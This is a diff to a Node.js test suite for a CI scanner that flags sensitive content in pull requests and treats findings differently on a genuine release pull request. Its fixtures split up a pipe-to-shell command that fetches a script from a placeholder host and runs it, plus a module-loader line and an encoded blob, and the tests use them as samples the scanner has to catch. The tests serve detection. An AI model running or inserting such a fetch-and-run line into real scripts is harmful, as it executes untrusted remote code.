@@ -1,6 +1,6 @@
 import test from "node:test";
 import assert from "node:assert/strict";
-import { execFileSync } from "node:child_process";
+import { execFileSync, spawnSync } from "node:child_process";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
@@ -21,6 +21,8 @@ const SCRIPT = path.resolve("scripts/check/check-pr-sensitive-content.mjs");
 const PIPE_TO_SHELL = "cu" + "rl -fsSL https://example.invalid/i.sh | " + "sh";
 const LOADER = "import { create" + "Require } from 'module';";
 const BLOB = "QUJD".repeat(60);
+// The CLI must not see the token or the event payload of the CI run that executes this file.
+const OFFLINE = { GH_TOKEN: "", GITHUB_TOKEN: "", GITHUB_EVENT_PATH: "" };
 
 const QUEUE_CONFIG = {
   label: "omni-queue",
@@ -325,7 +327,7 @@ test("an ordinary change has no finding, and the CLI exits 0 then 1", (t) => {
       const out = execFileSync(
         process.execPath,
         [SCRIPT, "--base=main", "--head=feature", "--no-waiver", ...extra],
-        { cwd: repo.dir, encoding: "utf8", env: { ...process.env, GH_TOKEN: "", GITHUB_TOKEN: "" } }
+        { cwd: repo.dir, encoding: "utf8", env: { ...process.env, ...OFFLINE } }
       );
       return { code: 0, out };
     } catch (error) {
@@ -357,7 +359,7 @@ test("a copied commit alone is a warning and the CLI exits 0", (t) => {
   const out = execFileSync(
     process.execPath,
     [SCRIPT, "--base=main", "--head=feature", "--no-waiver"],
-    { cwd: repo.dir, encoding: "utf8", env: { ...process.env, GH_TOKEN: "", GITHUB_TOKEN: "" } }
+    { cwd: repo.dir, encoding: "utf8", env: { ...process.env, ...OFFLINE } }
   );
   assert.match(out, /::warning title=\[pr-sensitive-content\] copied-commit::/);
   assert.match(out, /OK: 1 advisory finding\(s\), nothing blocking\./);
@@ -421,6 +423,7 @@ function runWithApi(t, routesFor, prepare = () => {}) {
         env: {
           ...process.env,
           GH_TOKEN: "test-token",
+          GITHUB_EVENT_PATH: "",
           GITHUB_REPOSITORY: "o/r",
           PR_NUMBER: "7",
           PR_HEAD_SHA: head,
@@ -589,6 +592,122 @@ test("the gate and the merge queue agree on the same approval data", () => {
     verdicts.push(queue);
   }
   assert.deepEqual([...new Set(verdicts)].sort(), [false, true]);
+});
+
+/** The payload GitHub writes to GITHUB_EVENT_PATH, by default for the release pull request. */
+function pullRequestEvent({ base = {}, head = {}, ...rest } = {}) {
+  const repo = { full_name: "o/r" };
+  return {
+    pull_request: {
+      base: { ref: "main", repo, ...base },
+      head: { ref: "release/v3.8.56", repo, ...head },
+      ...rest,
+    },
+  };
+}
+
+/** Blocking findings, one per line, run through the CLI with an event payload and no GitHub API. */
+function runWithEvent(t, event, { extra = [], findings = 1 } = {}) {
+  const repo = makeRepo(t);
+  repo.write("scripts/setup.sh", `${PIPE_TO_SHELL}\n`.repeat(findings));
+  repo.commit("chore: add a setup script");
+  const eventFile = path.join(repo.dir, ".event.json");
+  if (event !== undefined) {
+    fs.writeFileSync(eventFile, typeof event === "string" ? event : JSON.stringify(event));
+  }
+  const summaryFile = path.join(repo.dir, ".artifacts", "summary.md");
+  const args = ["--base=main", "--head=feature", `--summary-file=${summaryFile}`, ...extra];
+  const env = {
+    ...process.env,
+    ...OFFLINE,
+    GITHUB_EVENT_PATH: eventFile,
+    GITHUB_REPOSITORY: "o/r",
+  };
+  const res = spawnSync(process.execPath, [SCRIPT, ...args], {
+    cwd: repo.dir,
+    encoding: "utf8",
+    env,
+  });
+  const summary = fs.existsSync(summaryFile) ? fs.readFileSync(summaryFile, "utf8") : "";
+  return { code: res.status, out: res.stdout + res.stderr, summary };
+}
+
+test("the release pull request lists every finding as a warning and says why", (t) => {
+  const res = runWithEvent(t, pullRequestEvent());
+  assert.equal(res.code, 0, res.out);
+  assert.match(res.out, /::warning file=scripts\/setup.sh,line=1,title=/);
+  assert.doesNotMatch(res.out, /::error/);
+  assert.match(res.out, /OK: 1 finding\(s\) listed as warnings: this is the release pull request/);
+  assert.match(res.summary, /\| fetch-and-run \| [0-9a-f]{12} \| scripts\/setup.sh \| 1 \|/);
+  assert.match(res.summary, /this is the release pull request/);
+  assert.match(res.summary, /records no approval on a pull request into `main`/);
+});
+
+test("the list of the release pull request is never cut short", (t) => {
+  const release = runWithEvent(t, pullRequestEvent(), { findings: 45 });
+  assert.equal(release.code, 0, release.out);
+  assert.equal(release.out.match(/::warning file=scripts\/setup.sh,/g).length, 45);
+  assert.equal(release.summary.match(/^\| fetch-and-run \|/gm).length, 45);
+  assert.doesNotMatch(release.summary, /more\./);
+
+  const other = runWithEvent(t, pullRequestEvent({ head: { ref: "fix/x" } }), { findings: 45 });
+  assert.equal(other.code, 1, other.out);
+  assert.equal(other.summary.match(/^\| fetch-and-run \|/gm).length, 40);
+  assert.match(other.summary, /… and 5 more\./);
+});
+
+const NOT_THE_RELEASE = {
+  "a fork branch with a release name": pullRequestEvent({
+    head: { repo: { full_name: "someone/r" } },
+  }),
+  "a fork that was deleted": pullRequestEvent({ head: { repo: null } }),
+  "a feature branch into main, whatever its title and labels say": pullRequestEvent({
+    head: { ref: "fix/release-v3.8.56" },
+    title: "Release v3.8.56",
+    labels: [{ name: "release" }, { name: "protected-approved" }],
+  }),
+  "a release name with a suffix": pullRequestEvent({ head: { ref: "release/v3.8.56-rc.1" } }),
+  "a release name with a prefix": pullRequestEvent({ head: { ref: "wip/release/v3.8.56" } }),
+  "a release name without the patch number": pullRequestEvent({ head: { ref: "release/v3.8" } }),
+  "a release branch into another release branch": pullRequestEvent({
+    base: { ref: "release/v3.8.57" },
+  }),
+  "a feature branch into a release branch": pullRequestEvent({
+    base: { ref: "release/v3.8.56" },
+    head: { ref: "fix/something" },
+  }),
+  "a base whose name only starts with main": pullRequestEvent({ base: { ref: "main-next" } }),
+  "a release branch of this repository into the main of another one": pullRequestEvent({
+    base: { repo: { full_name: "someone/r" } },
+  }),
+  "the payload of another repository": pullRequestEvent({
+    base: { repo: { full_name: "someone/r" } },
+    head: { repo: { full_name: "someone/r" } },
+  }),
+  "an event without a pull request": { ref: "refs/heads/main" },
+  "a payload that is not JSON": "{",
+  "no payload at all": undefined,
+};
+
+test("no other pull request gets the release treatment", (t) => {
+  for (const [name, event] of Object.entries(NOT_THE_RELEASE)) {
+    const res = runWithEvent(t, event);
+    assert.equal(res.code, 1, `${name}\n${res.out}`);
+    assert.match(res.out, /::error file=scripts\/setup.sh,line=1,title=/, name);
+    assert.doesNotMatch(res.summary, /release pull request/, name);
+  }
+});
+
+test("the release pull request still fails when git cannot read the range", (t) => {
+  const res = runWithEvent(t, pullRequestEvent(), { extra: ["--base=no-such-branch"] });
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /FAIL: cannot read no-such-branch\.\.feature/);
+});
+
+test("--no-waiver reads the release pull request like any other", (t) => {
+  const res = runWithEvent(t, pullRequestEvent(), { extra: ["--no-waiver"] });
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /::error file=scripts\/setup.sh,line=1,title=/);
 });
 
 test("workflow command data is escaped", () => {
